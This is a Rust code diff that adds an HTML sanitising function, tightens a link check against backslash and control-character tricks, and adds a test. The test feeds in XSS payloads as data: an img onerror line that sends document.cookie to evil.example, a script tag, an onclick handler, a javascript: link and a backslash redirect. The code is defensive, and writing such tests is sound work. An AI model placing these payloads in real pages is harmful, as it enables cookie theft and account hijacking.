@@ -180,7 +180,24 @@ fn check_link_attrs(attrs: &str) -> Result<(), String> {
     }
 }
 
+/// `input` as it goes into a page: as it is when it passes [`check`], escaped when it does
+/// not. Everything stored was checked when it was saved, so this changes nothing for it.
+/// It is the second lock: a value that reached the database another way (a field that was
+/// plain text when it was written, an imported configuration) shows as text, never runs.
+pub fn trusted(input: &str) -> std::borrow::Cow<'_, str> {
+    if check(input).is_ok() {
+        std::borrow::Cow::Borrowed(input)
+    } else {
+        std::borrow::Cow::Owned(escape(input))
+    }
+}
+
 pub fn safe_href(href: &str) -> bool {
+    // Browsers drop tabs and newlines from an address and read `\` as `/`, so `/\evil.example`
+    // and `/<tab>/evil.example` would leave the site: neither belongs in an address.
+    if href.contains('\\') || href.chars().any(|c| c.is_control()) {
+        return false;
+    }
     let lower = href.trim_start().to_ascii_lowercase();
     ["https://", "http://", "mailto:", "tel:"]
         .iter()
@@ -245,6 +262,24 @@ pub fn escape(s: &str) -> String {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    /// What was not checked on the way in is text on the way out.
+    #[test]
+    fn unchecked_markup_is_shown_as_text() {
+        let good = "<p>Open <strong>8 to 4</strong>. <a href=\"/hours\">Hours</a></p>";
+        assert_eq!(trusted(good), good);
+        for bad in [
+            "<img src=x onerror=\"fetch('//evil.example/'+document.cookie)\">",
+            "<script>alert(1)</script>",
+            "<p onclick=\"x()\">Hi</p>",
+            "<p><a href=\"javascript:alert(1)\">x</a></p>",
+            "Plain words & no block",
+            "<p><a href=\"/\\evil.example\">x</a></p>",
+        ] {
+            let out = trusted(bad);
+            assert!(!out.contains('<'), "{bad} -> {out}");
+        }
+    }
 
     #[test]
     fn accepts_the_subset() {
